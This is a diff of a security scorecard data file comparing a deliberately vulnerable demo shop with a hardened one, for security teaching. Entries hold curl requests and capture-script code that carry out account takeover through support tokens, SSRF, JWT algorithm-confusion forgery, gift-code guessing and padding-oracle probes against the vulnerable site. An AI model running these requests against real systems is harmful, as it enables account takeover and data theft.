+          "note": "RealSec has no support-impersonation feature; the Support Access tab only links to the normal support form (shown here). The real user feature is the authenticated profile (profile.get).",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:get\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"bio\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\",\"creditBalance\":0.0,\"displayName\":\"Alice\",\"email\":\"alice@example.com\",\"id\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\",\"role\":\"CUSTOMER\"}}",
-          "shot": "",
-          "uiView": false
+          "shot": "/security/scorecard/27-rs-legit.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-attack",
           "site": "RealSec",
           "role": "Attacker probes the impersonation route",
           "verdict": "feature not present — 404",
-          "note": "No /api/user/support-access or /support-login exists; nothing mints a cross-account session. NOT counted as a control refusing an attack.",
+          "note": "No /api/user/support-access or /support-login exists; nothing mints a cross-account session. The /support-login path renders RealSec's not-found page. NOT counted as a control refusing an attack.",
           "curl": "curl -i -X POST \"$REALSEC/api/user/support-access\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"admin@example.com\"}'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "",
-          "uiView": false
+          "shot": "/security/scorecard/27-rs-attack.jpg",
+          "uiView": true
         }
       ],
       "controlSnippet": {
@@ -2664,11 +2664,11 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[27] = async (H) => {\n  await H.oss(\"oss-legit\", \"owner\", { role: \"User mints a support token for own session\", verdict: \"succeeds\", note: \"A support-access token is issued.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: OSS_OWNER } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"User mints a token for ANOTHER account\", verdict: \"ALSO succeeds — account takeover\", note: \"A token minted for any email logs the attacker in as that account.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@oss.com\" } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec has no support-impersonation feature; the Support Access tab only links to the normal support form. The real user feature is the authenticated profile (profile.get).\", kind: \"query\", path: \"profile:get\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the impersonation route\", verdict: \"feature not present — 404\", note: \"No /api/user/support-access or /support-login exists; nothing mints a cross-account session. NOT counted as a control refusing an attack.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@example.com\" } });\n};",
+          "code": "ROWS[27] = async (H) => {\n  const tokOf = (raw) => {\n    try {\n      const j = JSON.parse(raw.body || \"{}\");\n      if (j.supportLoginUrl) return j.supportLoginUrl;\n      const t = j.supportToken?.token || j.token || j.accessToken || j.access_token || null;\n      return t ? `/support-login?token=[redacted]}` : null;\n    } catch {\n      return null;\n    }\n  };\n  await H.oss(\"oss-legit\", \"owner\", { role: \"User mints a support token for own session\", verdict: \"succeeds\", note: \"A support-access token is issued; visiting the support-login link lands on the owner's own profile.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: OSS_OWNER }, ui: { url: tokOf, wait: 3000 } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"User mints a token for ANOTHER account\", verdict: \"ALSO succeeds — account takeover\", note: \"A token minted for any email logs the attacker in as that account — the support-login link lands on the VICTIM's profile (different account, elevated role).\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@oss.com\" }, ui: { url: tokOf, wait: 3000 } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec has no support-impersonation feature; the Support Access tab only links to the normal support form (shown here). The real user feature is the authenticated profile (profile.get).\", kind: \"query\", path: \"profile:get\", args: {}, ui: { url: \"/support\", wait: 1600 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the impersonation route\", verdict: \"feature not present — 404\", note: \"No /api/user/support-access or /support-login exists; nothing mints a cross-account session. The /support-login path renders RealSec's not-found page. NOT counted as a control refusing an attack.\", method: \"POST\", path: \"/api/user/support-access\", contentType: JSON_CT, body: { email: \"admin@example.com\" }, ui: { url: \"/support-login\", wait: 1500 } });\n};",
           "lang": "js",
           "lineStart": 637,
-          "lineEnd": 642,
-          "redacted": false
+          "lineEnd": 652,
+          "redacted": true
         }
       ],
       "notPresent": {
@@ -2752,8 +2752,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[28] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Request a reset\", verdict: \"ALSO leaks — token seed in the response\", note: \"The reset response exposes the md5(email+time) seed, so a victim's link is computable.\", method: \"POST\", path: \"/api/auth/forgot-password\", contentType: JSON_CT, body: { email: \"alice@example.com\" } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Probe the reset endpoint\", verdict: \"refused — no token/seed; route absent\", note: \"Password reset is Clerk's reset_password_email_code flow; there is no /api/auth/reset-password that returns a token or timestamp (404).\", method: \"POST\", path: \"/api/auth/reset-password\", contentType: JSON_CT, body: { email: \"alice@example.com\" } });\n};",
           "lang": "js",
-          "lineStart": 809,
-          "lineEnd": 812,
+          "lineStart": 819,
+          "lineEnd": 822,
           "redacted": false
         }
       ],
@@ -2849,8 +2849,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[29] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"screenshotUrl → internal URL\", verdict: \"ALSO succeeds — server fetches it (SSRF)\", note: \"The server fetches the attacker-supplied URL and returns its body.\", method: \"POST\", path: \"/api/support\", contentType: JSON_CT, body: { email: \"[email redacted]\", title: \"t\", description: \"d\", screenshotUrl: `${OSS}/internal` } });\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Valid support ticket\", verdict: \"allowed — positive control\", note: \"support.submit (convex/support.ts:13) stores an http(s) screenshot URL as text and never fetches it.\", kind: \"mutation\", path: \"support:submit\", args: { email: \"[email redacted]\", title: \"Need help\", description: \"Order question\", screenshotUrl: \"https://example.com/s.png\" } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"screenshotUrl → file://[path redacted]\", verdict: 'refused — \"valid http(s) URL\" required; never fetched', note: \"A non-http scheme is rejected; even a valid URL is stored as text, so there is no fetch and no SSRF.\", kind: \"mutation\", path: \"support:submit\", args: { email: \"[email redacted]\", title: \"t\", description: \"d\", screenshotUrl: \"file://[path redacted]\" } });\n};",
           "lang": "js",
-          "lineStart": 815,
-          "lineEnd": 819,
+          "lineStart": 825,
+          "lineEnd": 829,
           "redacted": true
         }
       ],
@@ -2942,8 +2942,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[30] = async (H) => {\n  await H.ossPage(\"oss-attack\", \"admin\", { role: \"Admin reached via a cracked MD5 hash\", verdict: \"ALSO succeeds — admin panel\", note: \"Admin passwords are stored as unsalted MD5; a leaked hash is trivially cracked and logs the attacker into the admin panel.\", url: \"/admin\", maxHeight: 1500 });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"RealSec stores no passwords at all; Clerk holds credentials (bcrypt) and issues the session. The real admin signs in and checkIsAdmin is true.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {} });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Attacker with a cracked hash\", verdict: \"refused — nothing to crack\", note: \"There is no password column and no MD5/SHA-1 in the schema or code; an attacker has no hash to crack and no /api/admin to reach (Unauthorized). Inspection row — the evidence is the schema/code.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n};",
           "lang": "js",
-          "lineStart": 822,
-          "lineEnd": 826,
+          "lineStart": 832,
+          "lineEnd": 836,
           "redacted": false
         }
       ],
@@ -3039,8 +3039,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[31] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"A predicted code redeems\", verdict: \"ALSO succeeds — code guessed\", note: \"Codes come from a time-seeded LCG, so one known code predicts others.\", method: \"POST\", path: \"/api/gift-cards/redeem\", contentType: JSON_CT, body: { code: \"JQSP-2G6N-G2ZY\" } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Buyer sends a gift card\", verdict: \"allowed — positive control\", note: \"giftCards.create (convex/giftCards.ts:54) mints a CSPRNG code and stores only its SHA-256.\", kind: \"action\", path: \"giftCards:create\", args: { amount: 25, recipientEmail: \"bob@example.com\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker guesses a code\", verdict: 'refused — \"Invalid or already redeemed\"', note: \"Codes are unpredictable and never stored or listed in plaintext; a guessed code does not redeem.\", kind: \"mutation\", path: \"giftCards:redeem\", args: { code: \"JQSP-2G6N-G2ZY\" } });\n};",
           "lang": "js",
-          "lineStart": 829,
-          "lineEnd": 833,
+          "lineStart": 839,
+          "lineEnd": 843,
           "redacted": false
         }
       ],
@@ -3132,8 +3132,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[32] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Malformed share tokens\", verdict: \"ALSO succeeds — padding oracle\", note: \"Distinguishable errors for malformed tokens let an attacker decrypt/forge a share token byte-by-byte.\", method: \"GET\", path: `/api/documents/share?token=[redacted]\"a\".repeat(64)}` });\n  const ord = await rsPlaceOrder(H, \"alice\");\n  let token = [redacted]\n  if (ord) {\n    const r = await H._cx(\"alice\", { kind: \"action\", path: \"orders:createShareLink\", args: { id: ord } });\n    token = [redacted] || \"{}\")?.value?.token ?? null;\n  }\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Holder of a real share token\", verdict: \"allowed — positive control\", note: \"orders.createShareLink (convex/orders.ts:281) mints a 256-bit random token; getShared (:314) resolves a valid token to a redacted view.\", kind: \"query\", path: \"orders:getShared\", args: { token: [redacted] ?? \"0\".repeat(64) } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"Any malformed / guessed token\", verdict: \"refused — uniform null\", note: \"Every bad token returns the same null (convex/orders.ts:317); there is no oracle, and mallory minting a link for alice's order gets \\\"Order not found\\\".\", kind: \"query\", path: \"orders:getShared\", args: { token: \"[redacted]\".repeat(64) } });\n};",
           "lang": "js",
-          "lineStart": 836,
-          "lineEnd": 846,
+          "lineStart": 846,
+          "lineEnd": 856,
           "redacted": true
         }
       ],
@@ -3172,7 +3172,7 @@
           "site": "OopsSec",
           "role": "Partner reads own orders with an issued token",
           "verdict": "succeeds",
-          "note": "The partner sandbox issues a token scoped to one partner's orders.",
+          "note": "The partner sandbox issues a token scoped to one partner's orders. API-level only: /api/partner/orders returns JSON — there is no partner dashboard that renders the orders.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/partner/orders\" \\\n  -H 'authorization: Bearer $CLERK_TOKEN redacted]'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"partnerId\":\"SUP-SANDBOX\",\"count\":3,\"orders\":[{\"purchaseOrderId\":\"PO-SBX-0001\",\"total\":240,\"notes\":\"Sandbox fixture — not a real commitment.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-SBX-0002\",\"total\":87.5,\"notes\":\"Sandbox fixture — not a real commitment.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-SBX-0003\",\"total\":1310.75,\"notes\":\"Sandbox fixture — not a real commitment.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"}]}",
           "shot": "",
@@ -3183,7 +3183,7 @@
           "site": "OopsSec",
           "role": "Forged HS256 token (RSA public key as HMAC secret)",
           "verdict": "ALSO succeeds — reads any partner",
-          "note": "The verifier accepts HS256 signed with the PUBLIC key, so any partner's orders are readable (algorithm confusion).",
+          "note": "The verifier accepts HS256 signed with the PUBLIC key, so any partner's orders are readable (algorithm confusion). API-level only: the dumped orders come back as /api/partner/orders JSON — no rendered page.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/partner/orders\" \\\n  -H 'authorization: Bearer $CLERK_TOKEN redacted]'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"partnerId\":\"SUP-LETTUCE\",\"count\":3,\"orders\":[{\"purchaseOrderId\":\"PO-2026-0087\",\"total\":6240,\"notes\":\"Organic produce, weekly. Landed cost 2.62 EUR/kg, margin 41%.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-2026-0155\",\"total\":9875.3,\"notes\":\"Renewal signed ahead of the open tender. Landed cost 2.10 EUR/kg, margin 44%. EDI credentials rotated: [flag redacted]\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"},{\"purchaseOrderId\":\"PO-2026-0161\",\"total\":3120,\"notes\":\"Dairy line added. Exclusivity clause until Q3.\",\"createdAt\":\"2026-12-18T16:28:35.731Z\"}]}",
           "shot": "",
@@ -3194,22 +3194,22 @@
           "site": "RealSec",
           "role": "Owner (alice)",
           "verdict": "n/a — feature removed by design",
-          "note": "RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256).",
+          "note": "RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256). Alice's own Orders page is shown.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-029\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-027\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-026\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-024\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-023\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-022\",\"state\":\"Amman Governorate\",\"st\n…truncated",
-          "shot": "",
-          "uiView": false
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-036\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-035\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-034\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-033\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-031\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-030\",\"state\":\"Amman Governorate\",\"st\n…truncated",
+          "shot": "/security/scorecard/33-rs-legit.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-attack",
           "site": "RealSec",
           "role": "Attacker probes the partner API",
           "verdict": "feature not present — 404",
-          "note": "No /api/partner/* and no /.well-known/jwks.json; there is no HS256 verifier to confuse. NOT counted as a control refusing an attack.",
+          "note": "No /api/partner/* and no /.well-known/jwks.json; there is no HS256 verifier to confuse. RealSec keeps the /partners marketing page but strips every exploitable surface — no sandbox-token panel, no published key. NOT counted as a control refusing an attack.",
           "curl": "curl -i -X GET \"$REALSEC/api/partner/orders\" \\\n  -H 'authorization: Bearer $CLERK_TOKEN redacted]'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "",
-          "uiView": false
+          "shot": "/security/scorecard/33-rs-attack.jpg",
+          "uiView": true
         }
       ],
       "controlSnippet": {
@@ -3234,10 +3234,10 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[33] = async (H) => {\n  const pem = (await H._oss(\"anon\", { method: \"GET\", path: \"/.well-known/partner-signing-key.pem\" })).body || \"\";\n  const claims = (sub) => ({ iss: \"https://oopssec.store\", sub, scope: \"orders:read\", exp: Math.floor(Date.now() / 1000) + 3600 });\n  const sb = await H._oss(\"anon\", { method: \"POST\", path: \"/api/partner/sandbox-token\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ supplierId: \"SUP-LETTUCE\" }) });\n  let legitTok = null;\n  try {\n    const j = JSON.parse(sb.body || \"{}\");\n    legitTok = j.token || j.accessToken || j.access_token || null;\n  } catch {}\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Partner reads own orders with an issued token\", verdict: legitTok ? \"succeeds\" : \"sandbox issuer response\", note: \"The partner sandbox issues a token scoped to one partner's orders.\", method: \"GET\", path: \"/api/partner/orders\", headers: legitTok ? { authorization: `Bearer ${legitTok}` } : {} });\n  const forged = forgeHs256(claims(\"SUP-LETTUCE\"), pem);\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Forged HS256 token (RSA public key as HMAC secret)\", verdict: \"ALSO succeeds — reads any partner\", note: \"The verifier accepts HS256 signed with the PUBLIC key, so any partner's orders are readable (algorithm confusion).\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256).\", kind: \"query\", path: \"orders:listMine\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the partner API\", verdict: \"feature not present — 404\", note: \"No /api/partner/* and no /.well-known/jwks.json; there is no HS256 verifier to confuse. NOT counted as a control refusing an attack.\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` } });\n};",
+          "code": "ROWS[33] = async (H) => {\n  const pem = (await H._oss(\"anon\", { method: \"GET\", path: \"/.well-known/partner-signing-key.pem\" })).body || \"\";\n  const claims = (sub) => ({ iss: \"https://oopssec.store\", sub, scope: \"orders:read\", exp: Math.floor(Date.now() / 1000) + 3600 });\n  const sb = await H._oss(\"anon\", { method: \"POST\", path: \"/api/partner/sandbox-token\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ supplierId: \"SUP-LETTUCE\" }) });\n  let legitTok = null;\n  try {\n    const j = JSON.parse(sb.body || \"{}\");\n    legitTok = j.token || j.accessToken || j.access_token || null;\n  } catch {}\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Partner reads own orders with an issued token\", verdict: legitTok ? \"succeeds\" : \"sandbox issuer response\", note: \"The partner sandbox issues a token scoped to one partner's orders. API-level only: /api/partner/orders returns JSON — there is no partner dashboard that renders the orders.\", method: \"GET\", path: \"/api/partner/orders\", headers: legitTok ? { authorization: `Bearer ${legitTok}` } : {} });\n  const forged = forgeHs256(claims(\"SUP-LETTUCE\"), pem);\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Forged HS256 token (RSA public key as HMAC secret)\", verdict: \"ALSO succeeds — reads any partner\", note: \"The verifier accepts HS256 signed with the PUBLIC key, so any partner's orders are readable (algorithm confusion). API-level only: the dumped orders come back as /api/partner/orders JSON — no rendered page.\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"n/a — feature removed by design\", note: \"RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256). Alice's own Orders page is shown.\", kind: \"query\", path: \"orders:listMine\", args: {}, ui: { url: \"/orders\", wait: 1800 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Attacker probes the partner API\", verdict: \"feature not present — 404\", note: \"No /api/partner/* and no /.well-known/jwks.json; there is no HS256 verifier to confuse. RealSec keeps the /partners marketing page but strips every exploitable surface — no sandbox-token panel, no published key. NOT counted as a control refusing an attack.\", method: \"GET\", path: \"/api/partner/orders\", headers: { authorization: `Bearer ${forged}` }, ui: { url: \"/partners\", wait: 1600 } });\n};",
           "lang": "js",
-          "lineStart": 645,
-          "lineEnd": 659,
+          "lineStart": 655,
+          "lineEnd": 669,
           "redacted": false
         }
       ],
